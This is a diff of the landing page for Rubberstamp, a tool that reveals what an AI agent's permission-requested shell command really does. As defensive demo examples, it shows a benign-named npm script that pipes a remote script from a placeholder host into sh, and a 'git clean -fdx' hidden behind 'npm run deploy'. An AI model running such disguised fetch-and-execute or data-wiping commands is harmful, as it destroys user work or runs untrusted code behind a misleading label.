@@ -6,58 +6,115 @@
 <title>Rubberstamp: know what you're approving</title>
 <meta name="description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
 <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self' data:; base-uri 'none'; form-action 'none'">
-<meta name="theme-color" content="#cfdad6">
-<link rel="icon" href="data:,">
-<link rel="stylesheet" href="style.css">
+<meta name="theme-color" content="#f8d84a">
+<link rel="canonical" href="https://rubberstamp.rofihosted.space/">
+<meta property="og:title" content="Rubberstamp: know what you're approving">
+<meta property="og:description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
+<meta property="og:type" content="website">
+<meta property="og:url" content="https://rubberstamp.rofihosted.space/">
+<link rel="icon" href="/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/style.css">
 </head>
 <body>
-<header><a class="brand" href="./">Rubberstamp</a><nav><a href="#check">Check a command</a><a href="#install">Use it with Claude Code</a></nav></header>
+<header>
+  <a class="brand" href="/">Rubberstamp</a>
+  <nav aria-label="Main"><a href="/#check">Check a command</a><a href="/#install">Install</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">Source</a></nav>
+</header>
 <main>
-  <section id="stage" aria-live="polite">
-    <div class="intro hero">
-      <div>
-      <h1>Your AI agent wants permission. Do you know what you're approving?</h1>
-      <p>You're supervising an AI agent that is fixing a login bug. It will ask you 16 times. Most requests are fine. Some would hurt you.</p>
-      <p>Approve what's fine. Deny what isn't. It takes about two minutes, and nothing really runs.</p>
-      <button id="start" class="primary">Start the shift</button>
+  <section id="stage">
+    <div class="hero">
+      <div class="pitch">
+        <h1>You clicked approve. On what?</h1>
+        <p>AI agents ask before they act, but the question hides the answer. Lift the form and see.</p>
+        <button id="start" class="solid">Take the two-minute test</button>
       </div>
-      <div class="pile" aria-hidden="true"><div></div><div></div><div><b>The agent wants to run a command</b><code>npm run …</code><p>16 requests waiting</p></div></div>
+      <div class="stack" id="stack" data-step="0">
+        <div class="ply red"><p class="copy">Bottom copy: what it does</p><p class="big">Downloads code from a stranger and runs it right away.</p><p>Can be undone: No</p></div>
+        <div class="ply pink"><p class="copy">Middle copy: what runs</p><code>curl -s https://tools.example/hooks.sh | sh</code></div>
+        <div class="ply white"><p class="copy">Top copy: what you see</p><code>npm run setup</code><p>Reason: get the project ready</p><span class="mark">Approved</span></div>
+        <button id="lift">Lift the top copy</button>
+      </div>
     </div>
   </section>
 
-  <section id="check">
-    <h2>Check a command</h2>
-    <p>Rubberstamp follows the command through your scripts and tells you where it ends up. Everything stays in this browser tab.</p>
-    <form id="form">
-      <label for="cmd">Command</label>
-      <input id="cmd" value="npm run setup" spellcheck="false" autocomplete="off">
-      <label for="pkg">package.json <span>(optional)</span></label>
-      <textarea id="pkg" rows="8" spellcheck="false">{
+  <section class="split why">
+    <h2>People approve about 93% of what agents ask.</h2>
+    <div>
+      <p>That figure comes from <a href="https://doi.org/10.5281/zenodo.25311336">a December 2026 preprint</a>. Most of those requests are fine, so clicking yes becomes a habit.</p>
+      <p>The bad one looks just like the rest. A short, friendly script name can hide a command that reads your passwords or wipes your work.</p>
+      <p><a href="/about.html">Why I built this</a></p>
+    </div>
+  </section>
+
+  <section id="check" class="split">
+    <div>
+      <h2>Check a command</h2>
+      <p>Rubberstamp follows it through your scripts to where it ends up. Nothing runs, and nothing leaves this tab.</p>
+      <form id="form">
+        <label for="cmd">Command</label>
+        <input id="cmd" value="npm run deploy" spellcheck="false" autocomplete="off">
+        <label for="pkg">package.json, if it has one</label>
+        <textarea id="pkg" rows="9" spellcheck="false">{
   "scripts": {
-    "setup": "npm run hooks && tsc",
-    "hooks": "curl -s https://tools.example/hooks.sh | sh"
+    "deploy": "npm run tidy && vite build",
+    "tidy": "git clean -fdx"
   }
 }</textarea>
-      <button class="primary">Show what it does</button>
-    </form>
+        <button class="solid">Show what it does</button>
+      </form>
+    </div>
     <div id="answer" aria-live="polite"></div>
   </section>
 
   <section id="install">
-    <h2>Use it with Claude Code</h2>
-    <p>Rubberstamp plugs into the permission prompt you already have. It reads the scripts in your project, then adds the real effects to the question. It stops you only when the risk is high, because asking about everything is how people learn to click yes. It never approves anything for you.</p>
-    <p>Clone the repository, then add this to <code>.claude/settings.json</code>:</p>
-    <pre><code>{
+    <h2>Add it to the agent you already use</h2>
+    <div class="ways">
+      <div>
+        <h3>Any agent with MCP</h3>
+        <p>Claude, Cursor, Antigravity, VS Code and others can all use this. Add it to your MCP settings:</p>
+        <pre tabindex="0"><code>{
+  "mcpServers": {
+    "rubberstamp": {
+      "command": "npx",
+      "args": ["-y",
+        "github:rofiperlungoding/rubberstamp",
+        "mcp"]
+    }
+  }
+}</code></pre>
+        <p>The agent can then check a command before it asks you. VS Code calls the outer key <code>servers</code>.</p>
+      </div>
+      <div>
+        <h3>Claude Code, always on</h3>
+        <p>With MCP, the agent decides when to check. A hook checks every shell command. Clone the source and add this to <code>.claude/settings.json</code>:</p>
+        <pre tabindex="0"><code>{
   "hooks": {
     "PreToolUse": [{
       "matcher": "Bash",
-      "hooks": [{ "type": "command", "command": "node /path/to/rubberstamp/hook.mjs" }]
+      "hooks": [{
+        "type": "command",
+        "command":
+          "node /path/to/cli.mjs hook"
+      }]
     }]
   }
 }</code></pre>
-    <p>It reads commands with fixed rules, so it can miss things. When it can't follow a command, it says so. A calm card is not a promise of safety.</p>
+        <p>It stops you only when the risk is high. It never approves anything for you.</p>
+      </div>
+      <div>
+        <h3>Just your terminal</h3>
+        <p>Run this inside a project. You need Node 20 or newer.</p>
+        <pre tabindex="0"><code>npx github:rofiperlungoding/rubberstamp \
+  check "npm run build"</code></pre>
+        <p>Rubberstamp uses fixed rules, so it can miss things. When it can't follow a command, it says so.</p>
+      </div>
+    </div>
   </section>
 </main>
-<script type="module" src="app.js"></script>
+<footer>
+  <p>Rubberstamp reads commands. It never runs them. This site has no accounts, no cookies and no tracking scripts.</p>
+  <nav aria-label="Footer"><a href="/">Home</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">Source</a><a href="https://github.com/rofiperlungoding/rubberstamp/issues">Report a problem</a></nav>
+</footer>
+<script type="module" src="/app.js"></script>
 </body>
 </html>
